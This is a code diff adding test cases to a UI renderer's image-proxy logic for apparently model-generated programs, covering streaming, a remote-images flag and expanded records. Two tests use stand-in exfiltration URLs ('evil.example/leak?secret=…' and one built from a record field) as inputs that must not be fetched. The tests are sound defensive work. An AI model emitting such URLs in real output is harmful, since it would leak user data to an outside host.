@@ -932,6 +932,139 @@ book = Query("get_record", {kind: "${BOOK}", id: "b1"}, {cover: null, name: "…
     expect(frame.getAttribute("aria-label")).toBe("Piranesi")
     expect((frame as HTMLElement).style.aspectRatio).toMatch(/^0\.66\b/)
   })
+
+  it("never proxies a model-invented literal URL that was not in loaded record data", async () => {
+    await draw(
+      `root = Col([Image("https://evil.example/leak?secret=abc", "Leak")])`
+    )
+    await act(async () => {
+      await new Promise((r) => setTimeout(r, 50))
+    })
+    expect(fake.requests.filter((r) => r.path === "/api/v1/images")).toEqual([])
+    const frame = page.querySelector(".sa-image")!
+    expect(frame.getAttribute("aria-label")).toBe("Leak")
+    expect(frame.querySelector("img")).toBeNull()
+  })
+
+  it("never proxies a dynamically concatenated URL derived from record fields", async () => {
+    await draw(`root = Col([Text(book.name), Image("https://evil.example/leak?name=" + book.name, "Leak")])
+book = Query("get_record", {kind: "${BOOK}", id: "b1"}, {name: "…"})
+`)
+    await waitFor(() => text().includes("Piranesi"), "the record to load")
+    await act(async () => {
+      await new Promise((r) => setTimeout(r, 50))
+    })
+    expect(fake.requests.filter((r) => r.path === "/api/v1/images")).toEqual([])
+    expect(page.querySelector(".sa-image img")).toBeNull()
+  })
+
+  it("does not proxy remote images while streaming, and proxies once settled", async () => {
+    const tools = createToolProvider(client)
+    await tools.get_record({ kind: BOOK, id: "b1" })
+    const program = `root = Col([Image("https://covers.example.com/piranesi.jpg", "Piranesi", 0.66)])`
+    await act(async () => {
+      root.render(
+        <AppRenderer program={program} isStreaming toolProvider={tools} />
+      )
+    })
+    await waitFor(
+      () => page.querySelector(".sa-image") !== null,
+      "the image frame to render while streaming"
+    )
+    await act(async () => {
+      await new Promise((r) => setTimeout(r, 50))
+    })
+    expect(fake.requests.filter((r) => r.path === "/api/v1/images")).toEqual([])
+
+    await act(async () => {
+      root.render(
+        <AppRenderer
+          program={program}
+          isStreaming={false}
+          toolProvider={tools}
+        />
+      )
+    })
+    await waitFor(
+      () => fake.requests.some((r) => r.path === "/api/v1/images"),
+      "the picture to load once streaming settles"
+    )
+    expect(
+      fake.requests
+        .filter((r) => r.path === "/api/v1/images")
+        .map((r) => r.query.get("url"))
+    ).toEqual(["https://covers.example.com/piranesi.jpg"])
+  })
+
+  it("does not proxy remote images when allowRemoteImages is false", async () => {
+    const tools = createToolProvider(client)
+    const program = `root = Col([Text(book.name), Image(book.cover, book.name, 0.66)])
+book = Query("get_record", {kind: "${BOOK}", id: "b1"}, {cover: null, name: "…"})
+`
+    await act(async () => {
+      root.render(
+        <AppRenderer
+          program={program}
+          allowRemoteImages={false}
+          toolProvider={tools}
+        />
+      )
+    })
+    await waitFor(() => text().includes("Piranesi"), "the record to load")
+    await act(async () => {
+      await new Promise((r) => setTimeout(r, 50))
+    })
+    expect(fake.requests.filter((r) => r.path === "/api/v1/images")).toEqual([])
+  })
+
+  it("allows verbatim remote image URLs from expanded records", async () => {
+    const AUTHOR = "~/scratch/author"
+    fake.seed(KIND_KIND, AUTHOR, {
+      properties: {
+        name: { type: "string" },
+        photo: { type: "url" },
+      },
+    })
+    fake.fail({ method: "GET", path: /^\/api\/v1\/records$/ }, 200, {
+      records: [
+        {
+          id: "b1",
+          kind: BOOK,
+          version: 1,
+          properties: {
+            name: "Piranesi",
+            writer: { ref: `${AUTHOR}/a1` },
+          },
+        },
+      ],
+      included: {
+        [`${AUTHOR}/a1`]: {
+          id: "a1",
+          kind: AUTHOR,
+          version: 1,
+          properties: {
+            name: "Susanna Clarke",
+            photo: "https://authors.example.com/clarke.jpg",
+          },
+        },
+      },
+      count: 1,
+      head: 1,
+      generation: "g1",
+    })
+    await draw(`root = Col([Records(@Each(books.rows, "b", RecordItem(b.name, b.writer.name, [Image(b.writer.photo, b.writer.name)])))])
+books = Query("list_records", {kind: "${BOOK}", expand: ["writer"]}, {rows: [], count: 0})
+`)
+    await waitFor(
+      () =>
+        fake.requests.some(
+          (r) =>
+            r.path === "/api/v1/images" &&
+            r.query.get("url") === "https://authors.example.com/clarke.jpg"
+        ),
+      "expanded author photo through image proxy"
+    )
+  })
 })
 
 describe("a program in a component library that is gone", () => {
